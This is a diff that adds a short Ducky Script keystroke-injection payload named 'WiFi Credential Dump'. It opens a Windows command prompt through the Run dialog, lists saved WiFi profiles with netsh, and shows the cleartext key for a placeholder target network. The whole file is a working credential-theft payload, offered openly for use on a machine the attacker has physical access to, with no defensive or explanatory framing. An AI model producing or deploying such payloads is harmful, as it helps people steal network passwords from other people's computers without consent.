@@ -1,0 +1,24 @@
+REM ================================================
+REM Payload: WiFi Credential Dump
+REM ================================================
+REM Lists WiFi profiles and reveals the key for a
+REM specified network.
+REM Uses: lib/open_cmd.dd
+REM ================================================
+
+REM --- Open CMD (lib/open_cmd.dd) ---
+DELAY 500
+GUI r
+DELAY 500
+STRING cmd
+ENTER
+DELAY 500
+
+REM --- Dump WiFi profiles ---
+STRING netsh wlan show profiles
+ENTER
+DELAY 500
+
+REM --- Show key for target network ---
+STRING netsh wlan show profile name="TARGET_WIFI_NAME" key=clear
+ENTER
